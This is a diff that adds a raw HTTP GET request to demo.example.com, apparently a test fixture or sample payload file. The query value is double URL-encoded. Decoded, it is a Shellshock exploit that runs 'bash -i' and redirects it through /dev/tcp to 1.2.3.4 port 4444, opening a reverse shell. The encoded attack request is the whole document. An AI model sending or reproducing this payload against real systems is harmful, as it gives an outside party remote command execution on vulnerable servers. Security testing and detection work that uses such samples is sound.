@@ -1,0 +1,4 @@
+GET /a?data=%2528%2529%2B%257B%2B%253A%253B%257D%253B%2Bbash%2B-i%2B%253E%2526%2B%252Fdev%252Ftcp%252F1.2.3.4%252F4444%2B0%253E%25261 HTTP/1.1
+Host: demo.example.com
+Connection: close
+
